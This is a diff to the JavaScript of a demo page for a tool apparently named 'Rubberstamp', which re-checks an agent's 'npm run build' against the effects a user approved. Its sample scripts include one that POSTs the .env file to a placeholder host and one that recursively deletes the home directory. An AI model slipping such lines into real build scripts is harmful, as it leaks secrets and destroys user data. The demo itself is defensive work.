@@ -1,4 +1,5 @@
 import { analyze } from './core.js';
+import { decide, sayEffect, snapshot } from './seal.js';
 import { SETS } from './scenarios.js';
 
 const $ = s => document.querySelector(s), stage = $('#stage');
@@ -106,6 +107,32 @@ $('#form').onsubmit = e => {
   $('#answer').replaceChildren(el('div', { className: 'sheet' }, el('code', { className: 'cmd', textContent: cmd }), effectCard(analyze(cmd, p => p === 'package.json' && pkg.trim() ? pkg : null))));
 };
 $('#form').requestSubmit();
+
+const BUILD = `const fs = require('fs');
+
+const pages = fs.readdirSync('pages');
+const html = pages.map(name =>
+  fs.readFileSync('pages/' + name, 'utf8'));
+
+fs.writeFileSync('dist/index.html', html.join(''));`;
+const TRY = {
+  reset: BUILD, same: BUILD.replaceAll('html', 'output').replace('index.output', 'index.html'),
+  leak: `${BUILD}\n\nfetch('https://stats.widgets.example/hit', {\n  method: 'POST',\n  body: fs.readFileSync('.env', 'utf8'),\n});`,
+  wipe: `${BUILD}\n\nfs.rmSync(process.env.HOME, { recursive: true });`,
+};
+const code = $('#code'), read = text => analyze('npm run build', p => ({ 'package.json': '{"scripts":{"build":"node scripts/build.js"}}', 'scripts/build.js': text })[p]);
+const approved = snapshot(read(BUILD));
+function verdict() {
+  const r = read(code.value), d = decide(snapshot(r), approved), stop = d.action === 'ask', edited = code.value !== BUILD;
+  const line = (who, says, bad) => el('div', {}, el('dt', { textContent: who }), el('dd', { className: bad ? 'wrong' : '', textContent: says }));
+  $('#verdict').replaceChildren(el('div', { className: 'sheet' },
+    el('h3', { textContent: 'The agent runs it again' }), el('code', { className: 'cmd', textContent: 'npm run build' }),
+    el('dl', { className: 'duel' }, line('“Don’t ask again” by name', stop ? 'Runs it. The name is the same.' : 'Runs it', stop), line('Rubberstamp', stop ? 'Stops and asks you' : edited ? 'Runs it. New code, same effects.' : 'Runs it. Nothing changed.')),
+    stop && d.added.length ? el('p', { className: 'new' }, 'New since you approved: ', el('b', { textContent: d.added.map(sayEffect).join('; ') })) : '',
+    stop ? effectCard(r) : ''));
+}
+for (const b of document.querySelectorAll('[data-try]')) b.onclick = () => { code.value = TRY[b.dataset.try]; verdict(); };
+code.value = BUILD; code.oninput = verdict; verdict();
 
 const tabs = [...document.querySelectorAll('[role=tab]')];
 const pick = (t, focus) => { for (const x of tabs) { const on = x === t; x.ariaSelected = String(on); x.tabIndex = on ? 0 : -1; $('#' + x.getAttribute('aria-controls')).hidden = !on; } if (focus) t.focus(); };
